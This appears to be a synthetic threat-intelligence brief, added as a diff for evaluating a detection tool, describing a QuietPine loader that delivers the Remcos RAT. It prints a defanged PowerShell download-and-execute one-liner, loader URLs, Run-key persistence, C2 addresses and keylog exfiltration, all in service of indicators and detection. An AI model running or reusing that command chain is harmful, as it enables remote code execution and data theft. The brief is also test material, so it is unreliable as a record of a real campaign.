@@ -1,0 +1,29 @@
+Threat brief: QuietPine loader delivers Remcos (synthetic excerpt for SmartYARA evaluation)
+
+Summary
+In late November we observed a phishing campaign that delivers the Remcos RAT through a
+small .NET loader we call QuietPine. The lure is an ISO attachment named Invoice_Nov.iso that
+contains a shortcut, Invoice_Nov.lnk, which runs a PowerShell one-liner. All network
+indicators below are defanged.
+
+Infection chain
+1. The shortcut runs powershell.exe -w hidden -ep bypass -c "iwr hxxps://cdn-assets-sync[.]top/q/pine.ps1 | iex".
+2. pine.ps1 downloads the loader from hxxp://185.234.72[.]19/dl/qpine.bin and saves it as
+   %APPDATA%\QuietPine\qpine_host.exe.
+3. qpine_host.exe injects the Remcos payload into the legitimate C:\Windows\Microsoft.NET\Framework\v4.0.30319\RegAsm.exe
+   (process hollowing, T1055.012). RegAsm.exe itself is a signed Microsoft binary and is not malicious;
+   only the injected code is.
+4. Persistence is a Run key: HKCU\Software\Microsoft\Windows\CurrentVersion\Run\QPineUpdate.
+5. Remcos creates the mutex Remcos_Mutex_Inj_qp77 and beacons to tcp://203.0.113.140:2404
+   and the backup C2 qpine-relay[.]xyz.
+
+Infrastructure notes
+The loader also contacts www.google.com and login.microsoftonline.com to test connectivity; both
+are legitimate services and should not be blocked. The C2 domain cdn-assets-sync[.]top was
+registered on 2026-11-18 and resolves to 185.234.72[.]19.
+
+Indicators
+SHA-256 of qpine_host.exe: 6f1e3c0a9b27d48e5a1f0c39e2d7b6a48c1f05e9d3a7b2c6e8f4a1d0c9b3e7f2
+Loader mutex: Global\QPine_Init_5521
+Exfiltration of the Remcos keylog file %APPDATA%\remcos\logs.dat to the C2 server.
+Detection: hunt for RegAsm.exe making outbound connections on port 2404 (MITRE T1071.001).
